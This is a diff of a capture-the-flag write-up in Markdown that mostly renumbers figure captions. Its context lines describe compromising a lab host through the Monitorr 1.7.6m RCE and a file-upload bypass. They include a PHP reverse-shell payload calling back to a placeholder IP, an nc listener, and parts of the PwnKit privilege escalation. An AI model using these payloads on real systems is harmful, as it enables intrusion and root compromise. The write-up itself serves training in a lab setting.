@@ -139,7 +139,7 @@ During the Rustscan service enumeration on port `443/tcp` (`ssl/http`), the `ssl
 
 ## 📸 Proof of Concept (PoC):
 ![Figure 1: RustScan and Nmap SSL certificate enumeration revealing Subject Alternative Names](./PoC/Screenshot_5.png)
-*Figure 1: RustScan + Nmap `ssl-cert` script output displaying discovered subdomains in the SAN field.*
+*Figure 2: RustScan + Nmap `ssl-cert` script output displaying discovered subdomains in the SAN field.*
 
 ---
 
@@ -160,7 +160,7 @@ echo "10.49.87.146 robyns-petshop.thm monitorr.robyns-petshop.thm beta.robyns-pe
 
 ## 📸 Proof of Concept (PoC):
 ![Figure 2: Updating /etc/hosts file with target IP and discovered domains using nano](./PoC/Screenshot_6.png)
-*Figure 2: Local DNS mapping added inside `/etc/hosts` via the `nano` editor.*
+*Figure 3: Local DNS mapping added inside `/etc/hosts` via the `nano` editor.*
 
 3. Verify local DNS resolution and HTTPS connectivity (ignoring self-signed certificate warnings with `-k`):
    ```bash
@@ -182,14 +182,14 @@ After enumerating the virtual hosts/subdomains, we discovered `https://monitorr.
    Upon navigating to the URL in Firefox, a security warning (`MOZILLA_PKIX_ERROR_SELF_SIGNED_CERT`) appeared due to a self-signed SSL certificate. We bypassed this by clicking **Advanced...** and selecting **Accept the Risk and Continue**.
 
   ![Bypassing Self-Signed SSL Certificate Warning](./PoC/Screenshot_11.png)
-*Figure X: Bypassing the self-signed SSL certificate warning (`MOZILLA_PKIX_ERROR_SELF_SIGNED_CERT`) to access the `monitorr.robyns-petshop.thm` subdomain.*
+*Figure 5: Bypassing the self-signed SSL certificate warning (`MOZILLA_PKIX_ERROR_SELF_SIGNED_CERT`) to access the `monitorr.robyns-petshop.thm` subdomain.*
 
 
 2. **Identifying Monitorr Version:**  
    Once inside, the **Monitorr** service monitoring dashboard loaded, displaying active services (`PetShop` and `Jellyfin`). Looking closely at the footer of the page, we identified the application version as **Monitorr v1.7.6m**, which is known to be vulnerable to unauthenticated Remote Code Execution (RCE).
 
 ![Monitorr Dashboard Version Disclosure](./PoC/Screenshot_12.png)
-*Figure X: Accessing the Monitorr dashboard on `monitorr.robyns-petshop.thm` and identifying the vulnerable version (`Monitorr 1.7.6m`) in the footer.*
+*Figure 6: Accessing the Monitorr dashboard on `monitorr.robyns-petshop.thm` and identifying the vulnerable version (`Monitorr 1.7.6m`) in the footer.*
 
 
 
@@ -209,7 +209,7 @@ searchsploit -m php/webapps/48980.py
 
 ## 📸 Proof of Concept (PoC):
 ![Searchsploit Result](./PoC/Screenshot_17.png)
-*Figure 1: Locating and copying the Monitorr 1.7.6m RCE exploit (`48980.py`) via Searchsploit*
+*Figure 7: Locating and copying the Monitorr 1.7.6m RCE exploit (`48980.py`) via Searchsploit*
 
 ---
 
@@ -227,7 +227,7 @@ specify params in format: python 48980.py target_url lhost lport
 
 ## 📸 Proof of Concept (PoC):
 ![Exploit Syntax](./PoC/Screenshot_18.png)
-*Figure 2: Checking required command-line arguments for `48980.py`*
+*Figure 8: Checking required command-line arguments for `48980.py`*
 
 ---
 
@@ -268,7 +268,7 @@ else:
 
 ## 📸 Proof of Concept (PoC):
 ![Exploit Script Configuration](./PoC/Screenshot_22.png)
-*Figure: Inspecting `48980.py` in `nano` with Burp Suite proxy enabled.*
+*Figure 9: Inspecting `48980.py` in `nano` with Burp Suite proxy enabled.*
 
 ### 2.6 Browser Network & Cookie Inspection
 Analyzing network traffic on `monitorr.robyns-petshop.thm` via Browser Developer Tools (**Network -> Cookies**) revealed a custom cookie required by the application (`marquee.php`) to validate requests:
@@ -278,7 +278,7 @@ Analyzing network traffic on `monitorr.robyns-petshop.thm` via Browser Developer
 
 ## 📸 Proof of Concept (PoC):
 ![Network Cookie Inspection](./PoC/Screenshot_23.png)
-*Figure 4: Identifying the `isHuman: "1"` request cookie in Browser Developer Tools*
+*Figure 10: Identifying the `isHuman: "1"` request cookie in Browser Developer Tools*
 
 ---
 ### 2.7 Exploitation: Monitorr RCE (EDB-ID: 48980)
@@ -304,7 +304,7 @@ A shell script should be uploaded. Now we try to execute it
 
 ## 📸 Proof of Concept (PoC):
 ![Monitorr 1.7.6m RCE Exploit Execution](./PoC/Screenshot_21.png)
-*Figure X: Executing the Monitorr 1.7.6m unauthenticated Remote Code Execution (RCE) exploit (`48980.py` / CVE-2020-28871) against `https://robyns-petshop.thm` to upload and trigger a reverse shell payload to `192.168.132.225` on port `443`.*
+*Figure 11: Executing the Monitorr 1.7.6m unauthenticated Remote Code Execution (RCE) exploit (`48980.py` / CVE-2020-28871) against `https://robyns-petshop.thm` to upload and trigger a reverse shell payload to `192.168.132.225` on port `443`.*
 
 
 
@@ -329,7 +329,7 @@ GIF89a<?php shell_exec("/bin/bash -c 'bash -i >& /dev/tcp/<YOUR_IP>/443 0>&1'");
 
 ## 📸 Proof of Concept (PoC):
 ![PHP Upload Error](./PoC/Screenshot_25.png)
-*Figure X: Intercepting and modifying the file upload request to /assets/php/upload.php in Burp Suite Repeater with Cookie: isHuman=1 and a GIF magic header (GIF89a213213123), where uploading she_ll.php triggers a server-side validation error (ERROR: she_ll.php is not an image...).*
+*Figure 12: Intercepting and modifying the file upload request to /assets/php/upload.php in Burp Suite Repeater with Cookie: isHuman=1 and a GIF magic header (GIF89a213213123), where uploading she_ll.php triggers a server-side validation error (ERROR: she_ll.php is not an image...).*
 
 
 
@@ -353,7 +353,7 @@ GIF89a<?php shell_exec("/bin/bash -c 'bash -i >& /dev/tcp/<YOUR_IP>/443 0>&1'");
 
 ## 📸 Proof of Concept (PoC):
 ![Successful Upload via .jpg.phtml](./PoC/Screenshot_26.png)
-*Figure X: Bypassing file upload restrictions in Monitorr using Burp Suite Repeater (`GIF89a` magic bytes and `.phtml` extension) to upload a PHP reverse shell.*
+*Figure 13: Bypassing file upload restrictions in Monitorr using Burp Suite Repeater (`GIF89a` magic bytes and `.phtml` extension) to upload a PHP reverse shell.*
 
 
 ### 3. Verifying & Triggering the Reverse Shell
@@ -376,6 +376,7 @@ nc -lvnp 443
 
 ## 📸 Proof of Concept (PoC):
 ![Directory Listing and Reverse Shell Trigger](./PoC/Screenshot_27.png)
+*Figure 14: Verifying the uploaded malicious payload (`she_ll.jpg.phtml`) inside the exposed `/assets/data/usrimg/` directory.*
 
 
 ### 2.9 Gaining Initial Access (Reverse Shell)
@@ -396,7 +397,7 @@ ls -la
 
 ## 📸 Proof of Concept (PoC):
 ![Netcat Reverse Shell](./PoC/Screenshot_28.png)
-*Figure 5: Receiving the reverse shell connection as `www-data` on port 443*
+*Figure 15: Receiving the reverse shell connection as `www-data` on port 443*
 
 ---
 
@@ -412,7 +413,7 @@ cat flag1.txt
 
 ## 📸 Proof of Concept (PoC):
 ![Flag 1 Captured](./PoC/Screenshot_29.png)
-*Figure 6: Listing `/var/www` and reading `flag1.txt`*
+*Figure 16: Listing `/var/www` and reading `flag1.txt`*
 
 ---
 
@@ -434,7 +435,7 @@ Among the returned binaries, `/usr/bin/pkexec` is present, which is potentially 
 
 ## 📸 Proof of Concept (PoC):
 ![Figure: Enumerating SUID binaries and identifying /usr/bin/pkexec](./PoC/Screenshot_30.png)
-*Figure: Searching for SUID binaries on the target machine and identifying `/usr/bin/pkexec`.*
+*Figure 17: Searching for SUID binaries on the target machine and identifying `/usr/bin/pkexec`.*
 
 ---
 
@@ -550,7 +551,7 @@ libc.execve(b'/usr/bin/pkexec', c_char_p(None), environ_p)
 
 ## 📸 Proof of Concept (PoC):
 ![Figure: Public CVE-2021-4034 Python exploit repository on GitHub](./PoC/Screenshot_33.png)
-*Figure: Sourcing the Python exploit (`CVE-2021-4034.py`) for PwnKit from GitHub.*
+*Figure 18: Sourcing the Python exploit (`CVE-2021-4034.py`) for PwnKit from GitHub.*
 
 ---
 
@@ -572,10 +573,10 @@ python3 exploit.py
 
 ## 📸 Proof of Concept (PoC):
 ![Figure: Hosting exploit.py on Python HTTP server and serving it to the target](./PoC/Screenshot_34.png)
-*Figure: Python HTTP server running on port 80 and delivering `exploit.py` to `10.49.82.103`.*
+*Figure 19: Python HTTP server running on port 80 and delivering `exploit.py` to `10.49.82.103`.*
 
 ![Figure: Downloading exploit.py into /tmp on the target machine](./PoC/Screenshot_35.png)
-*Figure: Transferring `exploit.py` to `/tmp` on the target host using `wget`.*
+*Figure 20: Transferring `exploit.py` to `/tmp` on the target host using `wget`.*
 
 
 Running the exploit immediately spawns a `root` shell (`uid=0(root)`). Finally, navigate to `/root` to read the root flag:
@@ -592,7 +593,7 @@ cat root.txt
 ## 📸 Proof of Concept (PoC):
 ![Figure: Executing exploit.py to gain root access and reading root.txt](./PoC/Screenshot_36.png)
 
-*Figure: Escalating privileges to `uid=0(root)` via `exploit.py` and retrieving the root flag from `/root/root.txt`.*
+*Figure 21: Escalating privileges to `uid=0(root)` via `exploit.py` and retrieving the root flag from `/root/root.txt`.*
 
 
 
